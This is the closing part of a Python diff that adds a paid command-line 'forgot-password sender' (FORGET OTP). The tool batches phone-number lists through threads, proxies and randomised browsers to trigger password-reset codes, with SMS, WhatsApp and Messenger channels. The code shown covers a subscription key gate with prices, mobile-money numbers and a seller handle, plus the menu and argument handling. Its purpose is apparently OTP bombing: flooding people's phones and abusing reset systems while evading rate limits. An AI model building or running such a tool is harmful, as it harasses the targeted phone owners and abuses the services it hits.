+                out.append((RED if r < 2 else GRN) + "█" + R)
+            elif k == "S":
+                out.append((DRED if r < 3 else DGRN) + "█" + R)
+            else:
+                out.append(" ")
+        w("  " + " " * pad + "".join(out))
+        time.sleep(0.045)
+
+def _parse_date(s):
+    s = (s or "").strip()
+    for fmt in ("%Y-%m-%d", "%d-%m-%Y", "%d/%m/%Y", "%Y/%m/%d"):
+        try:
+            return time.mktime(time.strptime(s, fmt))
+        except Exception:
+            continue
+    return None
+
+def _gate_entries(text):
+    out = []
+    for line in (text or "").splitlines():
+        line = line.strip()
+        if not line or line.startswith("#"):
+            continue
+        parts = re.split(r"[|,;\s]+", line)
+        key = parts[0].strip().lower()
+        exp = _parse_date(parts[1]) if len(parts) > 1 else None
+        if key:
+            out.append((key, exp))
+    return out
+
+def _gate_fetch():
+    hdr = {"User-Agent": "Mozilla/5.0", "Cache-Control": "no-cache", "Pragma": "no-cache"}
+    for _ in range(3):
+        try:
+            r = plain_requests.get(APPROVAL_URL, timeout=15, headers=hdr)
+            if r.status_code == 200:
+                return _gate_entries(r.text)
+        except Exception:
+            pass
+        time.sleep(1.2)
+    return None
+
+BOXW = WIDTH + 2
+
+def _box_top():
+    w("  " + RED + "┌" + "─" * BOXW + "┐" + R)
+
+def _box_bot():
+    w("  " + RED + "└" + "─" * BOXW + "┘" + R)
+
+def _box_sep():
+    w("  " + RED + "├" + "─" * BOXW + "┤" + R)
+
+def _row(txt=""):
+    n = len(_ANSI.sub("", txt))
+    w("  " + RED + "│" + R + txt + " " * max(0, BOXW - n) + RED + "│" + R)
+
+def _msg_box(text, col):
+    w("  " + col + "┌" + "─" * BOXW + "┐" + R)
+    w("  " + col + "│" + R + "  " + col + B + text + R +
+      " " * max(0, BOXW - 2 - len(text)) + col + "│" + R)
+    w("  " + col + "└" + "─" * BOXW + "┘" + R)
+
+def _gate_progress(label="checking key"):
+    w("  " + GRN + "server ok" + R + "  " + DIM + "·  " + label + R)
+    n = max(16, min(WIDTH - 8, 34))
+    for i in range(n + 1):
+        pct = int(i * 100 / n)
+        sys.stdout.write("\r  " + GRN + "█" * i + R + DIM + "░" * (n - i) + R +
+                         "  " + GRN + "%3d%%" % pct + R)
+        sys.stdout.flush()
+        time.sleep(0.016)
+    w()
+
+def _read_cache():
+    try:
+        if os.path.exists(KEY_CACHE):
+            with open(KEY_CACHE, encoding="utf-8", errors="ignore") as f:
+                raw = f.read().strip().lower()
+            if "|" in raw:
+                k, d = raw.split("|", 1)
+                return k.strip(), _parse_date(d)
+            return raw, None
+    except Exception:
+        pass
+    return "", None
+
+def _write_cache(key, exp):
+    try:
+        with open(KEY_CACHE, "w", encoding="utf-8") as f:
+            f.write(key.lower() + ("|" + time.strftime("%Y-%m-%d", time.localtime(exp)) if exp else ""))
+        _chmod600(KEY_CACHE)
+    except Exception:
+        pass
+
+def _left_days(exp):
+    if not exp:
+        return -1
+    return int((exp + 86399 - time.time()) // 86400)
+
+def _gate_grant(exp):
+    left = _left_days(exp)
+    _msg_box("✓  KEY MATCHED", GRN)
+    w()
+    _msg_box("✓  ACCESS GRANTED", GRN)
+    if left >= 0:
+        w()
+        w("  " + DIM + "expires " + time.strftime("%d.%m.%Y", time.localtime(exp)) +
+          "   ·   " + str(left) + " day(s) left" + R)
+    time.sleep(0.9)
+
+def gate():
+    global WIDTH
+    WIDTH = _tw()
+    clr()
+    w()
+    _draw_banner()
+    w()
+    w("  " + GRN + B + "O T P" + R + "  " + RED + "|" + R + "  " +
+      DIM + "forgot-password sender" + R)
+    w("  " + RED + "─" * (WIDTH + 4) + R)
+    w()
+
+    cached_key, cached_exp = _read_cache()
+
+    for attempt in range(1, 4):
+        _box_top()
+        _row()
+        _row("  " + RED + B + "SUBSCRIPTION REQUIRED TO USE THIS TOOL")
+        _box_sep()
+        _row("  " + GRN + B + "PRICE LIST")
+        _box_sep()
+        for d, tk, usd in (("3 DAYS", "150 TAKA", "1.20$"), ("7 DAYS", "300 TAKA", "2.20$"),
+                           ("15 DAYS", "500 TAKA", "3.90$"), ("30 DAYS", "900 TAKA", "7.10$")):
+            _row("  " + WH + "%-9s" % d + RED + "%-10s" % tk + R + "│   " + WH + usd + R)
+        _box_sep()
+        _row("  " + WH + "BKASH" + R + " : " + GRN + "01710538376" + R + "  (SEND MONEY)")
+        _row("  " + WH + "NAGAD" + R + " : " + GRN + "01626496924" + R + "  (SEND MONEY)")
+        _box_sep()
+        _row("  " + WH + "FOR OTHER INFORMATION INBOX")
+        _row("  " + GRN + "@SIYAMAHMED772" + R)
+        _box_sep()
+        _row("  " + WH + "YOUR KEY")
+        _box_sep()
+        try:
+            key = input("  " + RED + "│" + R + "  " + GRN + "▸ " + R).strip()
+        except EOFError:
+            key = ""
+        w("  " + RED + "└" + "─" * BOXW + "┘" + R)
+        w()
+
+        if not key:
+            _msg_box("✗  EMPTY KEY", BURNT)
+            w()
+            continue
+
+        _gate_progress()
+        entries = _gate_fetch()
+
+        if entries is None:
+            if cached_key and key.lower() == cached_key and _left_days(cached_exp) >= 0:
+                w()
+                w("  " + AMBER + "offline mode · cached key accepted" + R)
+                w()
+                _gate_grant(cached_exp)
+                return
+            _msg_box("✗  SERVER UNREACHABLE", BURNT)
+            w()
+            continue
+
+        hit = None
+        for k, exp in entries:
+            if k == key.lower():
+                hit = (k, exp)
+                break
+
+        if not hit:
+            _msg_box("✗  INVALID KEY   (%d/3)" % attempt, BURNT)
+            w("  " + DIM + "  buy access → @SIYAMAHMED772" + R)
+            w()
+            continue
+
+        k, exp = hit
+        left = _left_days(exp)
+        if exp and left < 0:
+            _msg_box("✗  KEY EXPIRED", BURNT)
+            w("  " + DIM + "  expired " + time.strftime("%d.%m.%Y", time.localtime(exp)) +
+              "  ·  renew → @SIYAMAHMED772" + R)
+            w()
+            continue
+
+        _write_cache(k, exp)
+        _gate_grant(exp)
+        return
+
+    _msg_box("✗  ACCESS DENIED", BURNT)
+    w()
+    sys.exit(1)
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument("-n", "--numbers")
+    ap.add_argument("-e", "--engine", choices=CHANNEL_ORDER)
+    ap.add_argument("-b", "--browser", choices=BROWSER_ORDER + ["random"])
+    ap.add_argument("-c", "--country")
+    ap.add_argument("-t", "--threads", type=int)
+    ap.add_argument("-l", "--lang", choices=["auto", "rotate", "fixed"])
+    ap.add_argument("-x", "--proxy", choices=["direct", "file", "single"])
+    ap.add_argument("-r", "--resume", action="store_true")
+    ap.add_argument("--any", action="store_true", help="allow whatsapp/messenger fallback")
+    ap.add_argument("--no-boot", action="store_true")
+    ap.add_argument("--no-gate", action="store_true")
+    a = ap.parse_args()
+
+    if not a.no_gate:
+        gate()
+
+    cfg = load_cfg()
+    if a.engine:
+        cfg["engine"] = a.engine
+    if a.browser:
+        cfg["browser"] = a.browser
+    if a.threads:
+        cfg["threads"] = max(1, a.threads)
+    if a.lang:
+        cfg["lang_mode"] = a.lang
+    if a.proxy:
+        cfg["proxy_mode"] = a.proxy
+    if a.country:
+        hit = find_country(a.country)
+        if hit:
+            cfg["default_cc"], cfg["default_iso"] = hit[0], hit[1]
+    if a.any:
+        cfg["sms_only"] = False
+    if any([a.engine, a.browser, a.threads, a.lang, a.proxy, a.country, a.any]):
+        save_cfg(cfg)
+
+    global proxy_list
+    proxy_list = load_proxies()
+
+    if not a.no_boot:
+        boot()
+
+    if a.numbers:
+        nums = load_numbers_file(a.numbers)
+        if a.resume:
+            done = load_done()
+            nums = [n for n in nums if n not in done]
+        run_batch(nums, cfg)
+        return
+
+    while True:
+        ch = menu(cfg)
+        if ch == "1":
+            nums = load_numbers_file(NUMBER_FILE) if os.path.exists(NUMBER_FILE) else []
+            if not nums:
+                w(BURNT + "  numbers.txt empty." + R); pause(); continue
+            if preflight(cfg, "FORGET OTP  ·  FILE"):
+                run_batch(nums, cfg)
+        elif ch == "2":
+            screen_paste(cfg)
+        elif ch == "3":
+            banner()
+            p = input(GY + "  path : " + R).strip().strip("'\"")
+            if p and os.path.exists(p):
+                nums = load_numbers_file(p)
+                if nums and preflight(cfg, "FORGET OTP  ·  PATH"):
+                    run_batch(nums, cfg)
+            else:
+                w(BURNT + "  not found." + R); pause()
+        elif ch == "4":
+            screen_channel(cfg)
+        elif ch == "5":
+            screen_country(cfg)
+        elif ch == "6":
+            step_browser(cfg)
+        elif ch == "7":
+            screen_settings(cfg)
+        elif ch == "8":
+            screen_lang(cfg)
+        elif ch == "9":
+            proxy_list = load_proxies()
+            screen_ip(cfg)
+            proxy_list = load_proxies()
+        elif ch == "d":
+            screen_diag(cfg)
+        elif ch == "r":
+            screen_results()
+        elif ch == "0":
+            clr(); w(GOLD + "\n  bye\n" + R); sys.exit(0)
+
+if __name__ == "__main__":
+    try:
+        main()
+    except KeyboardInterrupt:
+        spin_stop()
+        w(BURNT + "\n\n  stopped.\n" + R)
+        sys.exit(0)
